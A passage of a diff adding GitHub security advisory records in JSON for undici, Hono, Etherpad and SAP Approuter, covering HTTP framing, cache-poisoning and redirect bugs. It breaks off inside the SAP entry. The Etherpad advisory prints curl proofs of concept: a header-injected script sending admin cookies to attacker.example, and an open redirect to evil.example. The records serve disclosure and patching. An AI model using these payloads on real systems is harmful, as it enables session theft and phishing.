@@ -1,0 +1,2386 @@
+[
+  {
+    "ghsa_id": "GHSA-r53p-7pc4-xj5r",
+    "cve_id": "CVE-2026-18540",
+    "url": "https://api.github.com/advisories/GHSA-r53p-7pc4-xj5r",
+    "html_url": "https://github.com/advisories/GHSA-r53p-7pc4-xj5r",
+    "summary": "undici vulnerable to downstream response splitting via retry interceptor",
+    "description": "### Impact\n\nUndici's `interceptors.retry()` can resume a request after a partial response and append the resumed bytes to an already partially delivered body, while the application still receives the original response's status and headers. When that response carried a `Content-Length`, the application can receive a longer body. Applications that forward Undici's status, headers, and body downstream without recalculating framing, for example proxy or gateway applications, may emit a response whose body exceeds the forwarded `Content-Length`, and the excess bytes can be read as the start of a subsequent HTTP response (downstream response splitting or desynchronization).\n\nFor example, a `404 Not Found` with `Content-Length: 2` that sends one byte then closes can be resumed with an open-ended `Range` request, and the resumed `206 Partial Content` bytes are appended, so the application receives more than two body bytes while still seeing `Content-Length: 2`. The bug requires `interceptors.retry()` enabled, an attacker-controlled or faulty upstream, and a downstream forwarder that does not recalculate `Content-Length`.\n\n### Patches\n\nPatched in undici v6.28.1, v7.29.1, and v8.10.2. Upgrade to one of these or later.\n\n### Workarounds\n\n- Disable `interceptors.retry()` for untrusted upstreams, or set `maxRetries: 0`.\n- Remove or recalculate `Content-Length` before forwarding a response body assembled by Undici.",
+    "type": "reviewed",
+    "severity": "low",
+    "repository_advisory_url": "https://api.github.com/repos/nodejs/undici/security-advisories/GHSA-r53p-7pc4-xj5r",
+    "source_code_location": "https://github.com/nodejs/undici",
+    "identifiers": [
+      {
+        "value": "GHSA-r53p-7pc4-xj5r",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-18540",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/nodejs/undici/security/advisories/GHSA-r53p-7pc4-xj5r",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-18540",
+      "https://github.com/nodejs/undici/commit/0160a719063fb0a77f4fdf9500b9166b91e14329",
+      "https://github.com/nodejs/undici/commit/cd8af90b38ae33c2838d54a2d629774122effe95",
+      "https://github.com/nodejs/undici/commit/ce31bc824b578008faae5d3350da66c1b5f71548",
+      "https://hackerone.com/reports/3900104",
+      "https://hackerone.com/reports/3900615",
+      "https://cna.openjsf.org/security-advisories.html",
+      "https://github.com/nodejs/undici/releases/tag/v6.28.1",
+      "https://github.com/nodejs/undici/releases/tag/v7.29.1",
+      "https://github.com/nodejs/undici/releases/tag/v8.10.2",
+      "https://github.com/advisories/GHSA-r53p-7pc4-xj5r"
+    ],
+    "published_at": "2026-09-29T18:22:07Z",
+    "updated_at": "2026-09-29T18:22:08Z",
+    "github_reviewed_at": "2026-09-29T18:22:07Z",
+    "nvd_published_at": "2026-09-04T18:17:50Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": "< 6.28.1",
+        "first_patched_version": "6.28.1",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": ">= 7.0.0, < 7.29.1",
+        "first_patched_version": "7.29.1",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": ">= 8.0.0, < 8.10.2",
+        "first_patched_version": "8.10.2",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N",
+        "score": 3.7
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "samuel871211",
+          "id": 55658154,
+          "node_id": "MDQ6VXNlcjU1NjU4MTU0",
+          "avatar_url": "https://avatars.githubusercontent.com/u/55658154?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/samuel871211",
+          "html_url": "https://github.com/samuel871211",
+          "followers_url": "https://api.github.com/users/samuel871211/followers",
+          "following_url": "https://api.github.com/users/samuel871211/following{/other_user}",
+          "gists_url": "https://api.github.com/users/samuel871211/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/samuel871211/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/samuel871211/subscriptions",
+          "organizations_url": "https://api.github.com/users/samuel871211/orgs",
+          "repos_url": "https://api.github.com/users/samuel871211/repos",
+          "events_url": "https://api.github.com/users/samuel871211/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/samuel871211/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      },
+      {
+        "user": {
+          "login": "mcollina",
+          "id": 52195,
+          "node_id": "MDQ6VXNlcjUyMTk1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/52195?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/mcollina",
+          "html_url": "https://github.com/mcollina",
+          "followers_url": "https://api.github.com/users/mcollina/followers",
+          "following_url": "https://api.github.com/users/mcollina/following{/other_user}",
+          "gists_url": "https://api.github.com/users/mcollina/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/mcollina/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/mcollina/subscriptions",
+          "organizations_url": "https://api.github.com/users/mcollina/orgs",
+          "repos_url": "https://api.github.com/users/mcollina/repos",
+          "events_url": "https://api.github.com/users/mcollina/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/mcollina/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_developer"
+      },
+      {
+        "user": {
+          "login": "UlisesGascon",
+          "id": 5110813,
+          "node_id": "MDQ6VXNlcjUxMTA4MTM=",
+          "avatar_url": "https://avatars.githubusercontent.com/u/5110813?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/UlisesGascon",
+          "html_url": "https://github.com/UlisesGascon",
+          "followers_url": "https://api.github.com/users/UlisesGascon/followers",
+          "following_url": "https://api.github.com/users/UlisesGascon/following{/other_user}",
+          "gists_url": "https://api.github.com/users/UlisesGascon/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/UlisesGascon/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/UlisesGascon/subscriptions",
+          "organizations_url": "https://api.github.com/users/UlisesGascon/orgs",
+          "repos_url": "https://api.github.com/users/UlisesGascon/repos",
+          "events_url": "https://api.github.com/users/UlisesGascon/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/UlisesGascon/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_reviewer"
+      }
+    ],
+    "comments": 6,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N",
+      "score": 3.7
+    },
+    "epss": {
+      "percentage": 0.00309,
+      "percentile": 0.23522
+    }
+  },
+  {
+    "ghsa_id": "GHSA-crvj-82cr-hjcx",
+    "cve_id": "CVE-2026-84363",
+    "url": "https://api.github.com/advisories/GHSA-crvj-82cr-hjcx",
+    "html_url": "https://github.com/advisories/GHSA-crvj-82cr-hjcx",
+    "summary": "Hono: Query parser reads parameters after the URL fragment, causing cache-key and proxy interpretation differentials",
+    "description": "### Summary\n\nHono's query parsing does not stop at the URL fragment: a `?` appearing after a `#` is treated as the start of a query string. As a result, the application can read request parameters that no other component involved in handling the request can see.\n\n### Details\n\nA fragment is never part of the query, and every standard URL consumer — browsers, `new URL()`, reverse proxies — ignores everything from the first `#` onward. Hono's routing followed that rule; its query helpers did not.\n\nFor one and the same request, this produces an interpretation differential:\n\n- A component in front of the application that inspects the query string — filtering rules, parameter allow/deny lists, access logging — observes no parameters, while the application reads and acts on them.\n- The cache middleware removed the fragment when building its cache key, so a response influenced by parameters carried inside the fragment could be stored under a key that did not reflect them and later returned to other users.\n\nThe same divergence reaches request validation and any middleware that reads query parameters.\n\nThis requires a request target containing a literal `#` to reach the application. Deployments on runtimes that normalise such a target — including Cloudflare Workers — are not affected, and neither are those behind an intermediary that strips the fragment.\n\n### Impact\n\nAn attacker can cause the application to act on parameters that components in front of it never observe.\n\nThis may lead to:\n\n- filtering rules, allow/deny lists, and audit logging being blind to parameters the application still processes\n- a cached response being stored under a key that does not reflect the parameters used to produce it, and served to other users\n- stored cross-site scripting, where such a parameter is reflected into a cached HTML response without escaping\n\nThis issue affects applications that read query parameters and run on a runtime that passes a literal `#` through to the request URL.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/honojs/hono/security-advisories/GHSA-crvj-82cr-hjcx",
+    "source_code_location": "https://github.com/honojs/hono",
+    "identifiers": [
+      {
+        "value": "GHSA-crvj-82cr-hjcx",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-84363",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/honojs/hono/security/advisories/GHSA-crvj-82cr-hjcx",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-84363",
+      "https://github.com/honojs/hono/commit/9c28d724c5a7fb086ebaa812fdc1ad6e957c63bc",
+      "https://github.com/honojs/hono/releases/tag/v4.13.5",
+      "https://github.com/advisories/GHSA-crvj-82cr-hjcx"
+    ],
+    "published_at": "2026-09-08T21:22:50Z",
+    "updated_at": "2026-09-08T21:22:51Z",
+    "github_reviewed_at": "2026-09-08T21:22:50Z",
+    "nvd_published_at": "2026-09-01T21:18:47Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "hono"
+        },
+        "vulnerable_version_range": "< 4.13.5",
+        "first_patched_version": "4.13.5",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:H/A:N",
+        "score": 5.9
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:H/A:N",
+      "score": 5.9
+    },
+    "epss": {
+      "percentage": 0.00448,
+      "percentile": 0.39512
+    }
+  },
+  {
+    "ghsa_id": "GHSA-fjgc-3mj7-8rg8",
+    "cve_id": "CVE-2026-55087",
+    "url": "https://api.github.com/advisories/GHSA-fjgc-3mj7-8rg8",
+    "html_url": "https://github.com/advisories/GHSA-fjgc-3mj7-8rg8",
+    "summary": "ep_etherpad-lite: Cache-poisoning Cross-site Scripting and Open Redirect via x-proxy-path Header",
+    "description": "# GHSA-03 — `x-proxy-path` header reflected into admin HTML/JS/CSS (cache-poisoning XSS) and concatenated into redirect (open-redirect)\n\n**Severity:** Medium\n**CVSS v3.1 vector:** `CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N`\n**CVSS suggested base score:** ~6.1 — Medium\n  *(Re-validate in the first.gov calculator before filing. Score depends heavily on whether you assume a cooperative cache exists in front of the deployment — single-origin admin-only ops with no shared cache push toward 4.x; cache-poisoning against a CDN pushes toward 7.x.)*\n**CWE:** CWE-79 Improper Neutralization of Input During Web Page Generation, CWE-601 URL Redirection to Untrusted Site, CWE-444 Inconsistent Interpretation of HTTP Requests\n\n## Title\n\n`x-proxy-path` request header is interpolated into admin HTML/JS/CSS without sanitisation (cache-poisoning XSS) and into a `/p/:pad/timeslider` redirect target (open-redirect via protocol-relative URL)\n\n## Description\n\nEtherpad lets operators run behind a reverse proxy that prefixes every route with a subpath (e.g. `/pad/etherpad/...`). The proxy is expected to set `x-proxy-path: /pad/etherpad` on every request so that server-rendered links, asset URLs, and redirects know to include the prefix. Two server-side call sites historically processed this header:\n\n### Issue 3a — `src/node/hooks/express/admin.ts` (XSS, cache-poisoning)\n\nThe admin static-serving handler read `req.header('x-proxy-path')` and substituted it into the response body of every `.html`/`.js`/`.css` asset under `/admin/*` using `String.prototype.replaceAll`. The value was used **raw**, with no character filter and no `Vary` / `Cache-Control` headers on the response. Consequently:\n\n- An attacker who can issue a request with a chosen `x-proxy-path` value gets that value reflected into HTML/JS/CSS sent back to them. **Reflected XSS** on the admin origin (requires victim to be tricked into issuing the request from a context that interprets HTML).\n- More seriously, any reverse proxy or CDN in front of Etherpad that caches `/admin/index.html` keyed on URL alone (the common case — no `Vary` was set) will cache the poisoned response and serve it to subsequent admins. **Cache-poisoning XSS** against every admin that loads the same bundle from the same cache.\n\n### Issue 3b — `src/node/hooks/express/specialpages.ts` (open-redirect via protocol-relative URL)\n\nThe legacy `/p/:pad/timeslider` handler (direct visits without `?embed=1`) built a redirect target as:\n\n```ts\nres.redirect(302, `${proxyPath}/p/${encodeURIComponent(req.params.pad)}`);\n```\n\nA local `sanitizeProxyPath` helper filtered the character class but did NOT prevent values beginning with `//`. A request carrying `x-proxy-path: //evil.example` therefore produced a `Location: //evil.example/p/<pad>` header, which browsers interpret as a protocol-relative URL — equivalent to `https://evil.example/p/<pad>`. **Open redirect**, exploitable for phishing.\n\nBoth issues require the `x-proxy-path` header to actually reach Etherpad. In a hardened reverse-proxy deployment the proxy strips/overrides client headers, but Etherpad does not enforce this and self-hosted users with misconfigured proxies (or no proxy at all, where any client sets arbitrary headers) are exposed.\n\n## Severity rationale\n\n- **AV:N / AC:L / PR:N** — the admin path requires no authentication of the attacker. The victim of the XSS must be an authenticated admin who loads a poisoned cached response.\n- **UI:R** — victim must visit/interact with the admin UI.\n- **S:C** — scope changes (attacker context to admin origin).\n- **C:L / I:L** — XSS in the admin context can read/write admin-scoped data; full admin-account takeover requires additional CSRF-style chaining.\n\nCVSS lands at 6.1 (Medium). Operators behind a well-configured proxy that strips client `x-proxy-path` are not exposed.\n\n## Affected versions\n\n- **Admin XSS (Issue 3a):** `ep_etherpad-lite >= 2.1.0, <= 3.0.0`. The unsanitised `replaceAll(\"/admin\", req.header(PROXY_HEADER) + ...)` was present in [`63e9b2d` \"Fixed api header authorization\" (#6399)](https://github.com/ether/etherpad/commit/63e9b2d), first tagged in **v2.1.0** (2024-05-22). All releases through `v3.0.0` carry it.\n- **Open-redirect (Issue 3b):** `ep_etherpad-lite = 3.0.0`. The legacy timeslider redirect that concatenates the proxy path into a `Location` header was introduced in [`451bd9c` \"scrub history in-place on the pad URL\" (#7710)](https://github.com/ether/etherpad/commit/451bd9c) and first shipped in **v3.0.0**. Pre-v3 releases serve the timeslider directly without a redirect and are not exposed to this specific shape.\n- Combined fix-target range covered by the GHSA: `>= 2.1.0, <= 3.0.0`.\n\n## Patched versions\n\n- `ep_etherpad-lite >= 3.1.0` — the fix is on `develop` HEAD as commit `8c6104c`. Update this field with the actual tagged release version when it ships.\n\n## Proof of concept\n\n### XSS / cache poisoning\n\n```\ncurl -s 'https://pad.example/admin/index.html' \\\n  -H 'x-proxy-path: \"><script>fetch(\"https://attacker.example/?c=\"+document.cookie)</script><i a=\"'\n\n# If served by a shared cache without Vary on x-proxy-path, subsequent\n# requests to /admin/index.html (from any admin) get the same poisoned\n# HTML.\n```\n\n### Open redirect\n\n```\ncurl -i 'https://pad.example/p/foo/timeslider' \\\n  -H 'x-proxy-path: //evil.example'\n\n# HTTP/1.1 302 Found\n# Location: //evil.example/p/foo\n```\n\nA browser followed against the etherpad origin treats `//evil.example/p/foo` as `https://evil.example/p/foo`.\n\n## Workarounds\n\n- Configure the reverse proxy (nginx, traefik, HAProxy, etc.) to strip or overwrite `x-proxy-path` from inbound client requests. Most production deployments already do this; the bug only matters in deployments that don't.\n- For the timeslider redirect specifically: disable the legacy direct-timeslider URL by client-side routing to `/p/:pad` (the in-pad PadModeController handles history mode without ever loading the standalone timeslider).\n\n## Fix\n\nPatched in [`8c6104c`](https://github.com/ether/etherpad/commit/8c6104c) (PR [#7784](https://github.com/ether/etherpad/pull/7784)):\n\n1. Extracted `src/node/utils/sanitizeProxyPath.ts` — a single shared helper used by both admin.ts and specialpages.ts. The helper:\n   - returns `\"\"` when the header is absent;\n   - strips characters outside `[A-Za-z0-9_./-]`;\n   - collapses a leading `//+` to a single `/` (kills protocol-relative URLs);\n   - prepends `/` if the cleaned non-empty value doesn't already have one (so callers can always concatenate as an absolute prefix);\n   - rejects `..` traversal segments.\n2. admin.ts now emits `Vary: x-proxy-path` and `Cache-Control: private, no-store` on HTML/JS/CSS responses that varied by the header, so downstream caches cannot collapse responses across different header values.\n\n`src/node/hooks/express/specialpages.ts` — replace the local sanitiser with the shared one:\n\n```diff\n-const sanitizeProxyPath = (req: any): string => {\n-  const raw = req.header('x-proxy-path') || '';\n-  return raw.replace(/[^a-zA-Z0-9\\-_\\/\\.]/g, '');\n-};\n+import {sanitizeProxyPath} from '../../utils/sanitizeProxyPath';\n```\n\n`src/node/hooks/express/admin.ts` — sanitise the value AND emit cache-key/cache-control headers so a shared cache can't collapse responses across different proxy-path values:\n\n```diff\n   if (ext === \".html\" || ext === \".js\" || ext === \".css\") {\n-    if (req.header(PROXY_HEADER)) {\n+    const proxyPath = sanitizeProxyPath(req);\n+    if (proxyPath) {\n       let string = data.toString()\n-      dataToSend = string.replaceAll(\"/admin\", req.header(PROXY_HEADER) + \"/admin\")\n-      dataToSend = dataToSend.replaceAll(\"/socket.io\", req.header(PROXY_HEADER) + \"/socket.io\")\n+      dataToSend = string.replaceAll(\"/admin\", proxyPath + \"/admin\")\n+      dataToSend = dataToSend.replaceAll(\"/socket.io\", proxyPath + \"/socket.io\")\n     }\n+    res.setHeader('Vary', 'x-proxy-path');\n+    res.setHeader('Cache-Control', 'private, no-store');\n   }\n```\n\n## Resources\n\n- Patched in: https://github.com/ether/etherpad/pull/7784 (squash commit `8c6104c`).\n- Admin XSS vulnerable code introduced in: https://github.com/ether/etherpad/commit/63e9b2d (PR #6399), released in v2.1.0.\n- Open-redirect vulnerable code introduced in: https://github.com/ether/etherpad/commit/451bd9c (PR #7710), released in v3.0.0.\n\n## Credits\n\nReported during an internal security audit by Claude (via @JohnMcLear).",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/ether/etherpad/security-advisories/GHSA-fjgc-3mj7-8rg8",
+    "source_code_location": "https://github.com/ether/etherpad",
+    "identifiers": [
+      {
+        "value": "GHSA-fjgc-3mj7-8rg8",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-55087",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/ether/etherpad/security/advisories/GHSA-fjgc-3mj7-8rg8",
+      "https://github.com/ether/etherpad/pull/6399",
+      "https://github.com/ether/etherpad/pull/7710",
+      "https://github.com/ether/etherpad/pull/7784",
+      "https://github.com/ether/etherpad/commit/451bd9c3ebb0dded99dd0ff21811ee00e0940c29",
+      "https://github.com/ether/etherpad/commit/63e9b2d4eb303cd341022591bdf9484584db36e3",
+      "https://github.com/advisories/GHSA-fjgc-3mj7-8rg8"
+    ],
+    "published_at": "2026-08-13T13:46:07Z",
+    "updated_at": "2026-08-13T13:46:08Z",
+    "github_reviewed_at": "2026-08-13T13:46:07Z",
+    "nvd_published_at": null,
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "ep_etherpad-lite"
+        },
+        "vulnerable_version_range": ">= 2.1.0, <= 3.0.0",
+        "first_patched_version": "3.1.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+        "score": 6.1
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-79",
+        "name": "Improper Neutralization of Input During Web Page Generation"
+      },
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      },
+      {
+        "cwe_id": "CWE-601",
+        "name": "URL Redirection to Untrusted Site"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N",
+      "score": 6.1
+    },
+    "epss": {
+      "percentage": 0.00578,
+      "percentile": 0.47548
+    }
+  },
+  {
+    "ghsa_id": "GHSA-8xcm-r25x-g524",
+    "cve_id": "CVE-2026-16728",
+    "url": "https://api.github.com/advisories/GHSA-8xcm-r25x-g524",
+    "html_url": "https://github.com/advisories/GHSA-8xcm-r25x-g524",
+    "summary": "undici vulnerable to downstream response desynchronization via retry interceptor",
+    "description": "### Impact\n\nUndici's `interceptors.retry()` can deliver a response whose body length does not match the `Content-Length` header exposed to the application after a retry or resume of a partial response. Applications that use `interceptors.retry()` and forward upstream response headers and bodies downstream, for example proxy or gateway applications, may emit an invalid HTTP response with a stale `Content-Length` header. This can lead to downstream response desynchronization, connection hangs, or response corruption in clients or intermediaries that rely on the forwarded framing metadata.\n\nA malicious or faulty upstream can respond to a range request with a `206 Partial Content` response such as:\n\n```http\nContent-Range: bytes 0-99/300\nContent-Length: 300\n```\n\nand then send only 99 bytes before closing the socket. `interceptors.retry()` can then retry with `Range: bytes=99-99`, receive the final byte, and deliver a 100-byte body to the application while the response headers still contain `Content-Length: 300` from the first response.\n\nThe bug requires `interceptors.retry()` to be enabled, an upstream that returns a partial response with a mismatched framing header, and a downstream forwarder that does not remove or recalculate `Content-Length`.\n\n### Patches\n\nPatched in undici v6.28.0, v7.29.0, and v8.9.0. Users should upgrade to one of these versions or later.\n\n### Workarounds\n\n- Disable `interceptors.retry()` for untrusted upstreams.\n- Remove or recalculate `Content-Length` before forwarding a response body assembled or transformed by Undici.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/nodejs/undici/security-advisories/GHSA-8xcm-r25x-g524",
+    "source_code_location": "https://github.com/nodejs/undici",
+    "identifiers": [
+      {
+        "value": "GHSA-8xcm-r25x-g524",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-16728",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/nodejs/undici/security/advisories/GHSA-8xcm-r25x-g524",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-16728",
+      "https://github.com/nodejs/undici/commit/1b5a5312c3a7d7a30c31bf0d000b39a8a2531e1c",
+      "https://github.com/nodejs/undici/commit/2b3f749336d356bbbc50192f87f6cf7bc714721a",
+      "https://github.com/nodejs/undici/commit/4a9dafb16ff43880cf590e6d9c2aeee25fbff6d7",
+      "https://github.com/nodejs/undici/commit/4fd5a0c61e627f928b7003adc4ffe1e55ec63420",
+      "https://github.com/nodejs/undici/commit/cba3a52ac2e7abcc4e656d82af8579ea82c2bb9e",
+      "https://github.com/nodejs/undici/commit/e11a68ed4ff345c79402476f7a00d473443e318d",
+      "https://hackerone.com/reports/3828685",
+      "https://cna.openjsf.org/security-advisories.html",
+      "https://github.com/nodejs/undici/releases/tag/v6.28.0",
+      "https://github.com/nodejs/undici/releases/tag/v7.29.0",
+      "https://github.com/nodejs/undici/releases/tag/v8.9.0",
+      "https://github.com/advisories/GHSA-8xcm-r25x-g524"
+    ],
+    "published_at": "2026-08-03T19:24:33Z",
+    "updated_at": "2026-08-03T19:24:35Z",
+    "github_reviewed_at": "2026-08-03T19:24:33Z",
+    "nvd_published_at": "2026-07-29T21:17:46Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": "< 6.28.0",
+        "first_patched_version": "6.28.0",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": ">= 7.0.0, < 7.29.0",
+        "first_patched_version": "7.29.0",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": ">= 8.0.0, < 8.9.0",
+        "first_patched_version": "8.9.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+        "score": 4.8
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "samuel871211",
+          "id": 55658154,
+          "node_id": "MDQ6VXNlcjU1NjU4MTU0",
+          "avatar_url": "https://avatars.githubusercontent.com/u/55658154?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/samuel871211",
+          "html_url": "https://github.com/samuel871211",
+          "followers_url": "https://api.github.com/users/samuel871211/followers",
+          "following_url": "https://api.github.com/users/samuel871211/following{/other_user}",
+          "gists_url": "https://api.github.com/users/samuel871211/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/samuel871211/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/samuel871211/subscriptions",
+          "organizations_url": "https://api.github.com/users/samuel871211/orgs",
+          "repos_url": "https://api.github.com/users/samuel871211/repos",
+          "events_url": "https://api.github.com/users/samuel871211/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/samuel871211/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      },
+      {
+        "user": {
+          "login": "mcollina",
+          "id": 52195,
+          "node_id": "MDQ6VXNlcjUyMTk1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/52195?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/mcollina",
+          "html_url": "https://github.com/mcollina",
+          "followers_url": "https://api.github.com/users/mcollina/followers",
+          "following_url": "https://api.github.com/users/mcollina/following{/other_user}",
+          "gists_url": "https://api.github.com/users/mcollina/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/mcollina/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/mcollina/subscriptions",
+          "organizations_url": "https://api.github.com/users/mcollina/orgs",
+          "repos_url": "https://api.github.com/users/mcollina/repos",
+          "events_url": "https://api.github.com/users/mcollina/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/mcollina/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_developer"
+      },
+      {
+        "user": {
+          "login": "UlisesGascon",
+          "id": 5110813,
+          "node_id": "MDQ6VXNlcjUxMTA4MTM=",
+          "avatar_url": "https://avatars.githubusercontent.com/u/5110813?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/UlisesGascon",
+          "html_url": "https://github.com/UlisesGascon",
+          "followers_url": "https://api.github.com/users/UlisesGascon/followers",
+          "following_url": "https://api.github.com/users/UlisesGascon/following{/other_user}",
+          "gists_url": "https://api.github.com/users/UlisesGascon/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/UlisesGascon/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/UlisesGascon/subscriptions",
+          "organizations_url": "https://api.github.com/users/UlisesGascon/orgs",
+          "repos_url": "https://api.github.com/users/UlisesGascon/repos",
+          "events_url": "https://api.github.com/users/UlisesGascon/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/UlisesGascon/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_reviewer"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "score": 4.8
+    },
+    "epss": {
+      "percentage": 0.00288,
+      "percentile": 0.21527
+    }
+  },
+  {
+    "ghsa_id": "GHSA-8m85-wqg7-c529",
+    "cve_id": "CVE-2026-27690",
+    "url": "https://api.github.com/advisories/GHSA-8m85-wqg7-c529",
+    "html_url": "https://github.com/advisories/GHSA-8m85-wqg7-c529",
+    "summary": "SAP Approuter Vulnerable to HTTP Request Smuggling",
+    "description": "Due to an HTTP Request Smuggling vulnerability in SAP Approuter, an unauthenticated attacker could send a specially crafted HTTP request that leads to request-response desynchronization. This could result in the exposure of user responses and cause the system to become unavailable. This leads to a high impact on confidentiality and availability.",
+    "type": "reviewed",
+    "severity": "critical",
+    "repository_advisory_url": null,
+    "source_code_location": "",
+    "identifiers": [
+      {
+        "value": "GHSA-8m85-wqg7-c529",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-27690",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-27690",
+      "https://me.sap.com/notes/3720138",
+      "https://url.sap/sapsecuritypatchday",
+      "https://github.com/advisories/GHSA-8m85-wqg7-c529"
+    ],
+    "published_at": "2026-07-14T03:31:35Z",
+    "updated_at": "2026-09-01T21:21:22Z",
+    "github_reviewed_at": "2026-09-01T21:20:31Z",
+    "nvd_published_at": "2026-07-14T01:16:17Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
